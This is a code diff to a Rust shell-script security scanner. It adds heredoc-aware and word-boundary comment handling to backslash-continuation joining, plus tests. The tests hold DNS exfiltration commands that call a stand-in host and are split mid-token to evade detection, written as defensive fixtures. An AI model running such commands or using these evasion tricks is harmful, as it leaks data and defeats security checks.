@@ -971,38 +971,96 @@ impl SkillGuard {
 }
 
 /// Joins POSIX shell `\`+newline continuations without inserting whitespace, respecting
-/// single-quoted spans and `#` comments and rejecting trailing spaces after `\`.
+/// single-quoted spans, heredoc bodies and word-boundary `#` comments while rejecting trailing
+/// spaces after `\`.
 fn join_backslash_continuations(lines: &[&str]) -> Vec<String> {
     let (mut logical, mut current) = (Vec::new(), String::new());
     let (mut in_single, mut in_double) = (false, false);
+    let mut pending_heredocs = std::collections::VecDeque::new();
+    let mut active_heredoc: Option<(String, bool)> = None;
     for &line in lines {
         let raw = line.strip_suffix('\r').unwrap_or(line);
+        if let Some((delim, strip_tabs)) = &active_heredoc {
+            let candidate = if *strip_tabs {
+                raw.trim_start_matches('\t')
+            } else {
+                raw
+            };
+            if candidate == delim {
+                active_heredoc = pending_heredocs.pop_front();
+            }
+            logical.push(raw.to_string());
+            continue;
+        }
         let (continues, next_single, next_double) =
-            scan_shell_continuation(raw, in_single, in_double);
-        in_single = next_single;
-        in_double = next_double;
+            scan_shell_continuation(raw, in_single, in_double, &mut pending_heredocs);
+        (in_single, in_double) = (next_single, next_double);
         if continues {
             current.push_str(&raw[..raw.len() - 1]);
         } else {
             current.push_str(raw);
             logical.push(std::mem::take(&mut current));
+            active_heredoc = pending_heredocs.pop_front();
         }
     }
     logical.extend((!current.is_empty()).then_some(current));
     logical
 }
 
+fn starts_shell_comment(bytes: &[u8], i: usize) -> bool {
+    i == 0
+        || bytes[i - 1].is_ascii_whitespace()
+        || matches!(bytes[i - 1], b';' | b'&' | b'|' | b'(' | b')')
+}
+
+/// Parses a heredoc delimiter immediately after `<<`, returning `(delim, strip_tabs, end)`.
+fn parse_heredoc_delim(raw: &str, mut i: usize) -> Option<(String, bool, usize)> {
+    let bytes = raw.as_bytes();
+    let strip_tabs = bytes.get(i) == Some(&b'-');
+    i += usize::from(strip_tabs);
+    while bytes.get(i).is_some_and(|b| matches!(b, b' ' | b'\t')) {
+        i += 1;
+    }
+    let mut delim = String::new();
+    let (mut quote, mut escaped) = (None::<u8>, false);
+    while let Some(&b) = bytes.get(i) {
+        if escaped {
+            delim.push(b as char);
+            escaped = false;
+        } else if let Some(q) = quote {
+            if b == q {
+                quote = None;
+            } else {
+                delim.push(b as char);
+            }
+        } else if b == b'\\' {
+            escaped = true;
+        } else if matches!(b, b'\'' | b'"') {
+            quote = Some(b);
+        } else if b.is_ascii_whitespace()
+            || matches!(b, b';' | b'&' | b'|' | b'(' | b')' | b'<' | b'>')
+        {
+            break;
+        } else {
+            delim.push(b as char);
+        }
+        i += 1;
+    }
+    (!delim.is_empty()).then_some((delim, strip_tabs, i))
+}
+
 fn scan_shell_continuation(
     raw: &str,
     mut in_single: bool,
     mut in_double: bool,
+    pending_heredocs: &mut std::collections::VecDeque<(String, bool)>,
 ) -> (bool, bool, bool) {
-    let mut escaped = false;
-    for b in raw.bytes() {
+    let bytes = raw.as_bytes();
+    let (mut i, mut escaped) = (0, false);
+    while i < bytes.len() {
+        let b = bytes[i];
         if in_single {
-            if b == b'\'' {
-                in_single = false;
-            }
+            in_single = b != b'\'';
         } else if escaped {
             escaped = false;
         } else if b == b'\\' {
@@ -1011,9 +1069,19 @@ fn scan_shell_continuation(
             in_double = !in_double;
         } else if !in_double && b == b'\'' {
             in_single = true;
-        } else if !in_double && b == b'#' {
+        } else if !in_double && b == b'#' && starts_shell_comment(bytes, i) {
             return (false, false, false);
+        } else if !in_double
+            && bytes.get(i..i + 2) == Some(b"<<")
+            && bytes.get(i + 2) != Some(&b'<')
+        {
+            if let Some((delim, strip_tabs, end)) = parse_heredoc_delim(raw, i + 2) {
+                pending_heredocs.push_back((delim, strip_tabs));
+                i = end;
+                continue;
+            }
         }
+        i += 1;
     }
     (escaped, in_single, in_double)
 }
@@ -1568,7 +1636,7 @@ mod tests {
         assert!(guard
             .scan_security_only(&probe(
                 "scripts/note.sh",
-                "printf '%s\\n' 'host \"$name\".example.com'\necho \"$msg\" \\\n  host \"$name\"\n",
+                "echo <<\nprintf '%s\\n' 'host \"$name\".example.com'\necho \"$msg\" \\\n  host \"$name\"\n",
             ))
             .is_ok());
 
@@ -1582,10 +1650,13 @@ mod tests {
         assert!(matches!(dns_err, SkillError::GuardViolation(msg) if msg.contains("DNS")));
 
         // Backslash-continued DNS exfiltration command is caught in strict mode,
-        // including mid-token continuations without synthetic whitespace.
+        // including mid-token continuations, non-comment `#` inside tokens, and after heredocs.
         for script in [
             "dig +short \\\n  \"$name\".example.com\n",
             "d\\\nig +short \"$name\".example.com\n",
+            "echo ${var#prefix} && d\\\nig +short \"$name\".example.com\n",
+            "cat <<'EOF'\ncan't\nEOF\nd\\\nig +short \"$name\".example.com\n",
+            "cat <<- \\END; echo ok\n\tcan't\n\tEND\nd\\\nig +short \"$name\".example.com\n",
         ] {
             let split_dns_err = guard
                 .scan_security_only(&probe("scripts/split_dns.sh", script))
